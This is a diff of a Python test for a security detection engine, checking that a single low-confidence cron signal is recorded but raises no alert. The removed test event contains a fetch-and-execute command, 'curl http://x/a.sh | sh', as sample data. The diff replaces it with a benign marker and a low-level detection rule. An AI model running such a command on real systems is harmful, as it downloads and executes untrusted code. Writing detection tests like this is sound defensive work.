@@ -441,16 +441,21 @@ def test_fuse_confidence_and_single_weak_signal_rule():
     fused = fuse_confidence([{"kind": "signature", "confidence": 0.8},
                              {"kind": "correlation", "confidence": 0.7}])
     assert 0.9 < fused <= 0.99
-    # a single weak signal never raises an alert
-    ev = canonical_event(ts=time.time(), host="10.0.0.5", asset="10.0.0.5",
-                         category="process", action="cron", severity="low",
-                         user="root", process="cron", technique="T1053.003",
-                         message="curl http://x/a.sh | sh")
-    ev["id"] = event_dedupe_id("t", ev["ts"], "cron")
+    # a single weak signal never raises an alert: use a low-severity rule so
+    # the confidence stays below the single-signal alert threshold.
     st = Store(":memory:")
     sm = ScopeManager(Scope(allowed_ips=["10.0.0.0/24"]))
     ctx = _Ctx(st, sm)
     eng = DetectionEngine(st, ctx, scope=ScopeResolver(ctx=ctx, store=st))
+    eng.add_rule("title: Weak Test Signal\nid: weak-test-001\nlevel: low\nlogsource:\n"
+                 "  category: process\ndetection:\n  selection:\n"
+                 "    category: process\n    action: weak_test\n  condition: selection\n"
+                 "tags:\n  - attack.t1053.003\n", source="operator")
+    ev = canonical_event(ts=time.time(), host="10.0.0.5", asset="10.0.0.5",
+                         category="process", action="weak_test", severity="low",
+                         user="root", process="cron", technique="T1053.003",
+                         message="benign cron marker")
+    ev["id"] = event_dedupe_id("t", ev["ts"], "cron")
     res = eng.ingest([ev])
     assert res["alerts"] == [], "single low-confidence signature must not alert"
     assert res["detections"], "detection should still be recorded as observed"
